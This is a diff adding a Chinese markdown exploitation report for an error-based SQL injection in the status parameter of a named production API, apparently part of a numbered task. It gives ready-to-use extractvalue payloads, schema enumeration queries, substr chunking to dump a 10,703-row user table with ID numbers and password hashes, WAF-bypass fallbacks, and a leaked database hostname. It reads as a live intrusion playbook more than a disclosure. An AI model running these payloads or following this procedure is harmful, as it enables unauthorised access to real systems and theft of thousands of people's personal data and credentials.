@@ -1,0 +1,100 @@
+# api.st.xunying.co /api/v2/myConsignList status 报错型 SQL 注入
+
+## 0. 结论
+会员接口 `GET /api/v2/myConsignList` 的 `status` 参数被原样拼进 SQL 的 `WHERE`（`pc.status = <value>`），
+无引号转义/类型强转。目标 ThinkPHP 5.0.27 开启 `app_debug`，单引号即可触发 PDOException 1064
+并回显完整 Error SQL；用 `extractvalue` 报错可逐字节回显任意 SQL 表达式结果。
+
+实测已从该点读出整库元数据与业务数据：`database()=master_99sc_20260313`、MySQL `5.7.44-log`、
+`user()=Master_99sc_20260313@172.17.2.8`，经 `information_schema` 枚举出 **76 张表**，
+`fa_users` 共 **10703 行**（含 mobile / real_name / identity_card / password+salt / pay_password+money 等 PII 与口令哈希），
+`fa_admin` 2 行（32 位 md5 口令 + UUID 会话 token）。同页 Database Config 段还泄露 MySQL RDS 主机与库名。
+DB 账号 FILE 权限受限，`LOAD_FILE` 返回 NULL（连 `/etc/passwd` 也是 NOLOAD），不能经此读服务器源码。
+
+## 1. 前置条件
+- 任意**已注册会员**账号（无需管理员）：`POST /api/v1/login`（`application/x-www-form-urlencoded`，
+  `mobile=<自建测试号>&password=<REDACTED>`）→ `{"code":200,"msg":"登录成功","data":{"token":"..."}}`。
+- 后续请求带 `token: <token>` 头。
+- **无 token 时被鉴权墙挡住**：同请求返回 HTTP 200、82 字节 `{"code":0,"msg":"token 过期,请重新登录。"}`。
+  即注入面是「任意登录态可打」，不是完全匿名。
+- 直连目标（`curl --noproxy '*'`）；本机有代理时可能拿到代理页/被改写。
+- 目标 `app_debug=on`（否则不会有 Error SQL 回显，注入仍存在但要改盲注）。
+
+## 2. 基线：确认参数原样进 SQL
+```http
+GET /api/v2/myConsignList?status=1'&page=1&pagesize=20 HTTP/1.1
+Host: api.st.xunying.co
+token: <token>
+```
+→ HTTP 500（ThinkPHP System Error，约 75KB），`[10501] PDOException in Connection.php line 385`，
+`SQLSTATE[42000]: Syntax error 1064`，Error SQL 片段：
+```
+... INNER JOIN fa_product_consign pc ON g.id=pc.goods_id
+    AND pc.uid = <当前用户uid> AND pc.status = 1' AND pc.type = 1
+    LEFT JOIN fa_goods_category c ...
+```
+`uid` 条件是服务端附加的；`status` 值原样进入 SQL。
+
+## 3. 报错回显
+```http
+GET /api/v2/myConsignList?status=1%20AND%20extractvalue(1,concat(0x7e,(SELECT%20database())))&page=1&pagesize=20 HTTP/1.1
+Host: api.st.xunying.co
+token: <token>
+```
+→ HTTP 500，`SQLSTATE[HY000]: General error: 1105 XPATH syntax error: '~master_99sc_20260313'`
+
+确认可回显后，替换子查询即可取任意数据：
+- `SELECT CONCAT(database(),'|',@@version_compile_os)` → `'~master_99sc_20260313|Linux'`
+- `SELECT version()` → `5.7.44-log`；`SELECT user()` → `Master_99sc_20260313@172.17.2.8`
+- 表名：`SELECT table_name FROM information_schema.tables WHERE table_schema=database() LIMIT 0,1`
+- 列名：`SELECT GROUP_CONCAT(column_name) FROM information_schema.columns WHERE table_schema=database() AND table_name='fa_users'`
+- 行数：`SELECT COUNT(*) FROM fa_users`
+
+**关键限制**：`extractvalue` 回显约 32 字符（含前导 `~`），长值必须分段：
+`SELECT substr((SELECT ... ),1,30)`、`substr(...,31,30)` … 循环拼接；
+`GROUP_CONCAT` 仅适合短列名列表。
+
+## 4. 同页 Database Config（信息泄露）
+ThinkPHP Debug 页含：
+```
+hostname = rm-bp18g311d46aq82wj.mysql.rds.aliyuncs.com
+database = master_99sc_20260313
+prefix   = fa_
+charset  = utf8mb4
+```
+
+## 5. 全库读取实测结果（task#243 深度利用）
+| 对象 | 结果 |
+|---|---|
+| information_schema.tables | 76 张表：`fa_users` / `fa_user` / `fa_admin` / `fa_admin_log` / `fa_user_token` / `fa_users_login_log` / `fa_users_card` / `fa_sms` / `fa_config` / `fa_goods*` 等 |
+| `fa_users` | 10703 行；55+ 列，含 `id,uid,mobile,password,salt,pay_password,pay_salt,money,real_name,identity_card,wallet_balance,wallet_pay_password,is_merchants,auth` 等 |
+| `fa_admin` | 2 行；`password` 为 32 位 md5，`token` 为 UUID（值已脱敏 `<REDACTED>`），`username=admin` |
+| `fa_user_token` | 空表 → 说明 `/api/v1` 的会话不入 MySQL（token 由缓存/JWT 承载） |
+| 角色分布 | `uid=100000`（PHP_ADMIN_ADMIN_UID）`auth=0 is_merchants=0 is_test=0 status=1`；`auth=1` 用户 9469 个；`is_merchants=1` 6 个 uid；`is_test=1` 3 个 uid |
+
+取数载荷示例（读 `fa_users` 某列）：
+```
+status=1%20AND%20extractvalue(1,concat(0x7e,(SELECT%20substr(mobile,1,30)%20FROM%20fa_users%20LIMIT%200,1)))
+```
+逐行改 `LIMIT n,1`、逐段改 `substr` 偏移即可导出；亦可用
+`SELECT COUNT(*) FROM fa_users WHERE auth=1` 先做统计定位高价值行。
+
+## 6. 边界（已证否路径）
+```http
+status=1 AND extractvalue(1,concat(0x7e,IFNULL(LOAD_FILE('/etc/passwd'),'NOLOAD')))
+```
+→ `'~NOLOAD'`：DB 账号 `FILE` 权限/`secure_file_priv` 受限，不能经 SQL 注入读服务器文件/源码。
+`fa_user_token` 为空，不能靠该注入直接伪造/窃取 `/api/v1` 的在线会话 token（需另找缓存或 JWT 弱点）。
+
+## 7. 失败时的常见原因
+- 无 token 或 token 失效 → 82B `{"code":0,"msg":"token 过期,请重新登录。"}`，先重新登录。
+- HTTP 500 但无 Error SQL → `app_debug` 已关闭，改用布尔/时间盲注。
+- 403/空响应 → 先发 `status=1'` 这种低关键字载荷，区分 WAF 拦截与业务错误；再考虑编码/大小写绕过。
+- `extractvalue` 无回显 → 自定义异常页吞掉了错误，改 `updatexml` 或时间盲。
+- 注入结果为空但语法不报错 → 注意 `uid` 条件被服务端附加，子查询需用括号闭合。
+- 回显被截断 → `extractvalue` 上限约 32 字符，用 `substr` 分段，不要直接 GROUP_CONCAT 大字段。
+
+## 8. 影响
+任意普通会员（无需管理员）即可读取当前库全部业务数据：万级用户 PII（手机号、真实姓名、身份证号）、
+口令哈希与支付密码哈希、余额字段，以及后台管理员 md5 口令与 UUID 会话 token。
+结合 Debug 页泄露的 RDS 连接信息，可进一步评估数据库直达与横向面。
